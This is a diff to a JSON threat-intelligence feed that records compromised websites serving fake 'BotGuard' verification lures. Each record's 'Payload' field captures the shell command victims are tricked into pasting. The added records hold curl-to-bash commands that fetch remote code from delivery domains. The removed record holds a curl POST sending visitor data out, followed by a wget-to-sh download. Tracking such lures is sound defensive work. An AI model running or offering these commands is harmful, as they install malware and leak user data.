@@ -743,6 +743,21 @@
     "ScannedAt": "2026-11-29T21:45:37.462000+00:00"
   },
   {
+    "UrlDomain": "lesfilmsdunenuit.fr",
+    "DeliveryUrl": [
+      "ck5k262u.bennettmusiclabs.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "5.135.23.164"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u[.]bennettmusiclabs[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx2d1qd90e1u0omleu7nk6dn",
+    "ScannedAt": "2026-11-29T21:37:55.228000+00:00"
+  },
+  {
     "UrlDomain": "namma.global",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -2217,6 +2232,21 @@
     "ScannedAt": "2026-11-29T01:10:43.671000+00:00"
   },
   {
+    "UrlDomain": "www.pharmakeys.com",
+    "DeliveryUrl": [
+      "o98n39wi.aafilangkat.org"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "213.186.33.16"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'o98n39wi[.]aafilangkat[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx157bjp06j40oml87861ufz",
+    "ScannedAt": "2026-11-29T01:10:32.809000+00:00"
+  },
+  {
     "UrlDomain": "www.kiwirent.sk",
     "DeliveryUrl": [
       "cfverification.com"
@@ -2321,6 +2351,21 @@
     ],
     "ReportId": "cmx14a46c062y0omlgc8om30q",
     "ScannedAt": "2026-11-29T00:44:43.603000+00:00"
+  },
+  {
+    "UrlDomain": "modupar.com.br",
+    "DeliveryUrl": [
+      "gif40fpj.aafilangkat.org"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "192.185.217.14"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'gif40fpj[.]aafilangkat[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx141kim06200omlqwdq0w2h",
+    "ScannedAt": "2026-11-29T00:38:04.900000+00:00"
   },
   {
     "UrlDomain": "hiya.ie",
@@ -3328,31 +3373,5 @@
     ],
     "ReportId": "cmwz4gsnv0iq30omlwd650f6z",
     "ScannedAt": "2026-11-27T15:14:22.926000+00:00"
-  },
-  {
-    "UrlDomain": "staging.smilesbydelivery.com",
-    "DeliveryUrl": [
-      "browse-login.info",
-      "script.google.com",
-      "script-six-tawny.vercel.app",
-      "2fstaging.smilesbydelivery.com"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "64.23.183.142"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=450523a1-8869-470a-a865-c3ecd451a7a4&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fstaging[.]smilesbydelivery[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-27T14%3A33%3A10.700Z&lastShellAt=2026-11-27T14%3A33%3A10.700Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmwz31kbe0igo0oml2iq6jdj3",
-    "ScannedAt": "2026-11-27T14:34:32.668000+00:00"
   }
 ]
